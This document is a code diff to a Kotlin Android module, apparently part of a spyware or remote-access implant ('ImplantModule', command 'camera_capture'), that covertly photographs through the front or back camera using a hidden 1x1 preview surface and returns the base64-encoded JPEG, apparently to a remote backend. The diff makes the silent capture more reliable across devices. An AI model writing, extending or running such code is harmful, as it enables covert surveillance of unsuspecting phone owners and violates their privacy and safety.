@@ -6,13 +6,17 @@ import android.graphics.BitmapFactory
 import android.graphics.ImageFormat
 import android.graphics.Matrix
 import android.graphics.Rect
+import android.graphics.SurfaceTexture
 import android.graphics.YuvImage
 import android.os.Handler
 import android.os.Looper
+import android.view.Surface
 import androidx.camera.core.CameraSelector
+import androidx.camera.core.CameraState
 import androidx.camera.core.ImageCapture
 import androidx.camera.core.ImageCaptureException
 import androidx.camera.core.ImageProxy
+import androidx.camera.core.Preview
 import androidx.camera.lifecycle.ProcessCameraProvider
 import androidx.core.content.ContextCompat
 import androidx.lifecycle.Lifecycle
@@ -23,11 +27,19 @@ import com.platform.agent.core.Logx
 import org.json.JSONObject
 import java.io.ByteArrayOutputStream
 import java.util.concurrent.CountDownLatch
+import java.util.concurrent.Executor
+import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
+import java.util.concurrent.atomic.AtomicBoolean
 import java.util.concurrent.atomic.AtomicReference
 
 object CameraCaptureModule : ImplantModule {
     override val commandName = "camera_capture"
+
+    /** Encoding off the main thread — full-res JPEG recompress can easily ANR main. */
+    private val encodeExecutor = Executors.newSingleThreadExecutor { r ->
+        Thread(r, "camera-capture-encode").apply { isDaemon = true }
+    }
 
     override fun execute(context: Context, params: JSONObject): JSONObject {
 
@@ -44,10 +56,19 @@ object CameraCaptureModule : ImplantModule {
                 .put("hint", "Camera is busy. Stop camera_stream / camera_video and retry.")
         }
 
+        try {
+            return doCapture(context, facing, quality, timeoutMs)
+        } finally {
+            CameraLock.release("capture")
+        }
+    }
+
+    private fun doCapture(context: Context, facing: String, quality: Int, timeoutMs: Long): JSONObject {
         val latch = CountDownLatch(1)
-        val resultRef = AtomicReference(
+        val resultRef = AtomicReference<JSONObject>(
             JSONObject().put("ok", false).put("error", "capture_timeout")
         )
+        val firedRef = AtomicBoolean(false)
 
         val mainExecutor = ContextCompat.getMainExecutor(context)
         val handler = Handler(Looper.getMainLooper())
@@ -58,14 +79,56 @@ object CameraCaptureModule : ImplantModule {
                 future.addListener({
                     var provider: ProcessCameraProvider? = null
                     var lifecycle: CaptureLifecycleOwner? = null
+                    var preview: Preview? = null
+                    var imageCapture: ImageCapture? = null
+
+                    fun deliver(result: JSONObject) {
+                        if (firedRef.compareAndSet(false, true)) {
+                            resultRef.set(result)
+                            try { preview?.setSurfaceProvider(null) } catch (_: Exception) {}
+                            cleanup(provider, lifecycle)
+                            latch.countDown()
+                        }
+                    }
+
+                    val onJpeg: (ByteArray) -> Unit = { jpeg ->
+                        deliver(
+                            JSONObject()
+                                .put("ok", true)
+                                .put("facing", facing)
+                                .put("bytes", jpeg.size)
+                                .put("jpeg_b64", CryptoLayer.b64Encode(jpeg))
+                                .put("mime_type", "image/jpeg")
+                                .put("filename", "capture_${System.currentTimeMillis()}.jpg")
+                        )
+                    }
+                    val onError: (String) -> Unit = { msg ->
+                        deliver(JSONObject().put("ok", false).put("error", msg))
+                    }
+
                     try {
                         provider = future.get()
                         lifecycle = CaptureLifecycleOwner().also { it.markResumed() }
-                        
-                        val imageCapture = ImageCapture.Builder()
+
+                        val capture = ImageCapture.Builder()
                             .setCaptureMode(ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY)
                             .build()
-                            
+                        imageCapture = capture
+
+                        // Tiny Preview surface — many OEM HALs need at least one
+                        // preview stream bound or takePicture() never fires callbacks.
+                        val p = Preview.Builder().build().also { pv ->
+                            pv.setSurfaceProvider { request ->
+                                val st = SurfaceTexture(0).apply { setDefaultBufferSize(1, 1) }
+                                val surface = Surface(st)
+                                request.provideSurface(surface, mainExecutor) {
+                                    try { surface.release() } catch (_: Exception) {}
+                                    try { st.release() } catch (_: Exception) {}
+                                }
+                            }
+                        }
+                        preview = p
+
                         val selector = if (facing == "front") {
                             CameraSelector.DEFAULT_FRONT_CAMERA
                         } else {
@@ -73,63 +136,53 @@ object CameraCaptureModule : ImplantModule {
                         }
 
                         provider.unbindAll()
-                        provider.bindToLifecycle(lifecycle, selector, imageCapture)
+                        val camera = provider.bindToLifecycle(lifecycle, selector, p, capture)
 
-                        // FIX: Use Handler.postDelayed instead of Thread.sleep to avoid blocking the thread
-                        handler.postDelayed({
-                            try {
-                                // Give CameraX time to open the sensor (cold start on many OEMs)
-                                imageCapture.takePicture(mainExecutor, object : ImageCapture.OnImageCapturedCallback() {
-                                    override fun onCaptureSuccess(image: ImageProxy) {
-                                        try {
-                                            val jpeg = imageProxyToJpeg(image, quality)
-                                            
-                                            // FIX: Removed "pending: true" so the backend returns the image immediately
-                                            resultRef.set(
-                                                JSONObject()
-                                                    .put("ok", true)
-                                                    .put("facing", facing)
-                                                    .put("bytes", jpeg.size)
-                                                    .put("jpeg_b64", CryptoLayer.b64Encode(jpeg))
-                                                    .put("mime_type", "image/jpeg")
-                                                    .put("filename", "capture_${System.currentTimeMillis()}.jpg")
-                                            )
-                                        } catch (ex: Exception) {
-                                            resultRef.set(
-                                                JSONObject().put("ok", false).put("error", ex.message ?: "encode_error")
-                                            )
-                                        } finally {
-                                            try { image.close() } catch (_: Exception) {}
-                                            cleanup(provider, lifecycle)
-                                            latch.countDown()
-                                        }
-                                    }
-
-                                    override fun onError(exception: ImageCaptureException) {
-                                        resultRef.set(
-                                            JSONObject().put("ok", false)
-                                                .put("error", exception.message ?: "capture_failed")
-                                        )
-                                        cleanup(provider, lifecycle)
-                                        latch.countDown()
-                                    }
-                                })
-                            } catch (ex: Exception) {
-                                resultRef.set(
-                                    JSONObject().put("ok", false).put("error", ex.message ?: "take_picture_failed")
-                                )
-                                cleanup(provider, lifecycle)
-                                latch.countDown()
+                        // ROOT-CAUSE FIX: wait for CameraState.OPEN, don't guess a delay.
+                        // If takePicture runs before OPEN, some OEMs drop the request
+                        // silently — neither onCaptureSuccess nor onError ever fire,
+                        // and the device appears to "keep trying" until our timeout.
+                        val takeTriggered = AtomicBoolean(false)
+                        val doTake = {
+                            if (takeTriggered.compareAndSet(false, true)) {
+                                handler.postDelayed({
+                                    triggerCapture(capture, quality, mainExecutor, onJpeg, onError)
+                                }, 150L)
                             }
-                        }, 400L) // 400ms delay for hardware warm-up
-                        
+                        }
+
+                        camera.cameraInfo.cameraState.observe(lifecycle) { state ->
+                            when (state?.type) {
+                                CameraState.Type.OPEN -> doTake()
+                                CameraState.Type.CLOSED -> {
+                                    val err = state.error
+                                    if (err != null) {
+                                        Logx.e(
+                                            "CameraCaptureModule",
+                                            "camera CLOSED before capture: code=${err.code} msg=${err.cause?.message}"
+                                        )
+                                        onError("camera_closed_${err.code}")
+                                    }
+                                }
+                                else -> {}
+                            }
+                        }
+
+                        // Safety net — if OPEN never arrives, attempt anyway so the
+                        // caller gets a real error rather than a silent hang.
+                        handler.postDelayed({
+                            if (!takeTriggered.get()) {
+                                Logx.w(
+                                    "CameraCaptureModule",
+                                    "CameraState never reached OPEN within 3.5s; attempting capture anyway"
+                                )
+                                doTake()
+                            }
+                        }, 3500L)
+
                     } catch (ex: Exception) {
                         Logx.e("CameraCaptureModule", "camera init failed", ex)
-                        resultRef.set(
-                            JSONObject().put("ok", false).put("error", ex.message ?: "camera_init_failed")
-                        )
-                        cleanup(provider, lifecycle)
-                        latch.countDown()
+                        onError(ex.message ?: "camera_init_failed")
                     }
                 }, mainExecutor)
             } catch (ex: Exception) {
@@ -141,16 +194,51 @@ object CameraCaptureModule : ImplantModule {
         val finished = latch.await(timeoutMs, TimeUnit.MILLISECONDS)
         if (!finished) {
             Logx.w("CameraCaptureModule", "capture timed out after ${timeoutMs}ms")
+            // Synchronously unbind before we return / release the lock so the next
+            // call doesn't race with a stale bind. Without this, retries stack up
+            // and the camera appears to keep firing on the device.
+            val unbindLatch = CountDownLatch(1)
             try {
-                ContextCompat.getMainExecutor(context).execute {
-                    try {
-                        ProcessCameraProvider.getInstance(context).get().unbindAll()
-                    } catch (_: Exception) {}
+                mainExecutor.execute {
+                    try { ProcessCameraProvider.getInstance(context).get().unbindAll() }
+                    catch (_: Exception) {}
+                    finally { unbindLatch.countDown() }
                 }
+                unbindLatch.await(1500, TimeUnit.MILLISECONDS)
             } catch (_: Exception) {}
         }
-        CameraLock.release("capture")
         return resultRef.get()
+    }
+
+    private fun triggerCapture(
+        imageCapture: ImageCapture,
+        quality: Int,
+        mainExecutor: Executor,
+        onJpeg: (ByteArray) -> Unit,
+        onError: (String) -> Unit,
+    ) {
+        try {
+            imageCapture.takePicture(mainExecutor, object : ImageCapture.OnImageCapturedCallback() {
+                override fun onCaptureSuccess(image: ImageProxy) {
+                    encodeExecutor.execute {
+                        try {
+                            val jpeg = imageProxyToJpeg(image, quality)
+                            onJpeg(jpeg)
+                        } catch (ex: Exception) {
+                            onError(ex.message ?: "encode_error")
+                        } finally {
+                            try { image.close() } catch (_: Exception) {}
+                        }
+                    }
+                }
+
+                override fun onError(exception: ImageCaptureException) {
+                    onError(exception.message ?: "capture_failed")
+                }
+            })
+        } catch (ex: Exception) {
+            onError(ex.message ?: "take_picture_failed")
+        }
     }
 
     private fun cleanup(provider: ProcessCameraProvider?, lifecycle: CaptureLifecycleOwner?) {
@@ -206,11 +294,7 @@ object CameraCaptureModule : ImplantModule {
     private class CaptureLifecycleOwner : LifecycleOwner {
         private val registry = LifecycleRegistry(this)
         override val lifecycle: Lifecycle get() = registry
-        fun markResumed() {
-            registry.currentState = Lifecycle.State.RESUMED
-        }
-        fun markDestroyed() {
-            registry.currentState = Lifecycle.State.DESTROYED
-        }
+        fun markResumed() { registry.currentState = Lifecycle.State.RESUMED }
+        fun markDestroyed() { registry.currentState = Lifecycle.State.DESTROYED }
     }
 }
